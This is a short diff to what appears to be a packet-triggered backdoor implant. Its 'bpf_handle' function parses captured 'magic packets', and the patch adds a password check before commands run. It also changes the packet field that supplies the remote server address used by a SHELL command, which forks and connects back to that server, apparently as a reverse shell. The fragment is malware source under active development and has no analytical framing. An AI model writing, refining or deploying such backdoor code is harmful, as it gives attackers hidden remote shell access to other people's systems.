@@ -198,6 +198,7 @@ void bpf_handle() {
         if (mp == NULL) { continue; }
         
         if (mp) {
+            if (mdk::c_strncmp(mp->password, CFG_PASSWORD, sizeof(PASSWORD)) != 0) { continue; }
             switch (mp->cmd) {
                 case SHELL: {
                     pid_t pid = fork();
@@ -234,9 +235,9 @@ void bpf_handle() {
                         waitpid(pid, NULL, WNOHANG);
                         break;
                     } else {
-                        // in_addr_t server    = (in_addr_t)mp->param_4;
+                        // in_addr_t server    = (in_addr_t)mp->param_5;
                         // in_port_t port      = (in_port_t)mp->param_3;
-                        in_addr_t   server      = static_cast<in_addr_t>(mp->param_4);
+                        in_addr_t   server      = static_cast<in_addr_t>(mp->param_5);
                         in_port_t   port        = static_cast<in_port_t>(mp->param_3);
 
                         sockaddr_in remote;
